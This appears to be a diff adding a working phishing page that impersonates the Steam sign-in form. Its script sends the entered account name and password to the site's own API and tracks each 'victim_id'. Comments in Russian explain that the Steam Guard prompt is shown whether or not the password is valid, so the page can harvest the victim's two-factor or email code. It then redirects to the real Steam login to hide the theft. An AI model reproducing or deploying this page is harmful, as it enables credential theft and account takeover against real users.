@@ -1,0 +1,157 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sign In</title>
+    <link rel="stylesheet" href="/static/steam.css">
+</head>
+<body class="steam-login">
+    <div class="login-container">
+        <div class="steam-logo">STEAM<span>®</span></div>
+        <h2 class="login-title" id="formTitle">Sign in to Steam</h2>
+
+        <form id="loginForm">
+            <div class="form-group" id="loginGroup">
+                <label>Steam account name</label>
+                <input type="text" id="username" name="username" required autocomplete="off">
+            </div>
+
+            <div class="form-group" id="passGroup">
+                <label>Password</label>
+                <input type="password" id="password" name="password" required>
+            </div>
+
+            <div class="form-group hidden" id="guardGroup">
+                <label id="guardLabel">Steam Guard Code</label>
+                <input type="text" id="guardCode" placeholder="Enter code" maxlength="5" autocomplete="off">
+                <div style="font-size: 12px; color: #8f98a0; margin-top: 4px;" id="guardHint"></div>
+            </div>
+
+            <div class="checkbox-group" id="rememberGroup">
+                <input type="checkbox" id="remember" name="remember">
+                <label for="remember">Remember me on this computer</label>
+            </div>
+
+            <button type="submit" class="btn-signin" id="submitBtn">Sign In</button>
+        </form>
+
+        <a href="#" class="help-link" id="helpLink">Help, I can't sign in</a>
+
+        <div class="qr-section" id="qrSection">
+            <div style="font-size: 13px; color: #8f98a0; margin-bottom: 10px;">Or sign in with QR</div>
+            <div class="qr-placeholder">[QR CODE]</div>
+            <div style="font-size: 12px; color: #66c0f4; margin-top: 10px; cursor: pointer;">Use the Steam Mobile App to sign in</div>
+        </div>
+    </div>
+
+    <script>
+        let currentVictimId = null;
+        let savedUsername = "";
+        let savedPassword = "";
+        let isEmail = false;
+        let attemptCount = 0;
+        let passwordWasValid = false;
+
+        document.getElementById('loginForm').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            const btn = document.getElementById('submitBtn');
+            const guardGroup = document.getElementById('guardGroup');
+            const guardCode = document.getElementById('guardCode').value.trim();
+
+            btn.style.opacity = '0.6';
+
+            // Второй этап — Guard/Email код
+            if (!guardGroup.classList.contains('hidden') && guardCode) {
+                btn.textContent = 'Verifying...';
+                attemptCount++;
+
+                const fd = new FormData();
+                fd.append('username', savedUsername);
+                fd.append('password', savedPassword);
+                fd.append('code', guardCode);
+                fd.append('is_email', isEmail);
+                fd.append('victim_id', currentVictimId);
+
+                try {
+                    const r = await fetch('/api/login_guard', { method: 'POST', body: fd });
+                    const data = await r.json();
+
+                    if (data.success) {
+                        btn.textContent = 'Success!';
+                        btn.style.background = '#5c7e10';
+                        setTimeout(() => window.location.href = data.redirect, 600);
+                    } else if ((data.bad_code || data.needs_guard || data.needs_email) && attemptCount < 3) {
+                        btn.style.opacity = '1';
+                        btn.textContent = 'Submit';
+                        document.getElementById('guardCode').value = '';
+                        document.getElementById('guardCode').style.borderColor = '#c0392b';
+                        document.getElementById('guardHint').textContent = `Invalid code. Attempt ${attemptCount}/3. Try again.`;
+                        document.getElementById('guardCode').focus();
+                    } else {
+                        // Редиректим на настоящий Стим в любом случае
+                        btn.textContent = 'Redirecting...';
+                        setTimeout(() => window.location.href = 'https://store.steampowered.com/login/?redir=', 800);
+                    }
+                } catch (err) {
+                    btn.style.opacity = '1';
+                    btn.textContent = 'Sign In';
+                    setTimeout(() => window.location.href = 'https://store.steampowered.com/login/?redir=', 1500);
+                }
+                return;
+            }
+
+            // Первый этап — логин-пароль
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+
+            btn.textContent = 'Checking...';
+
+            const fd = new FormData();
+            fd.append('username', username);
+            fd.append('password', password);
+
+            try {
+                const r = await fetch('/api/login', { method: 'POST', body: fd });
+                const data = await r.json();
+
+                savedUsername = username;
+                savedPassword = password;
+                currentVictimId = data.victim_id;
+                attemptCount = 0;
+
+                // ВСЕГДА показываем Guard, независимо от валидности пароля
+                // Это ключевой момент — жертва не знает, верный ли пароль
+                document.getElementById('loginGroup').classList.add('hidden');
+                document.getElementById('passGroup').classList.add('hidden');
+                document.getElementById('rememberGroup').classList.add('hidden');
+                document.getElementById('qrSection').classList.add('hidden');
+                document.getElementById('helpLink').classList.add('hidden');
+
+                if (data.needs_email) {
+                    isEmail = true;
+                    document.getElementById('formTitle').textContent = 'Email Verification';
+                    document.getElementById('guardLabel').textContent = 'Email Verification Code';
+                    document.getElementById('guardHint').textContent = 'Check your email (including spam) for the Steam verification code';
+                } else {
+                    isEmail = false;
+                    document.getElementById('formTitle').textContent = 'Steam Guard';
+                    document.getElementById('guardLabel').textContent = 'Steam Guard Code';
+                    document.getElementById('guardHint').textContent = 'Enter the code from your Steam Mobile Authenticator app';
+                }
+
+                document.getElementById('guardGroup').classList.remove('hidden');
+                document.getElementById('guardCode').focus();
+
+                btn.style.opacity = '1';
+                btn.textContent = 'Submit';
+
+            } catch (err) {
+                btn.style.opacity = '1';
+                btn.textContent = 'Sign In';
+                setTimeout(() => window.location.href = 'https://store.steampowered.com/login/?redir=', 1500);
+            }
+        });
+    </script>
+</body>
+</html>
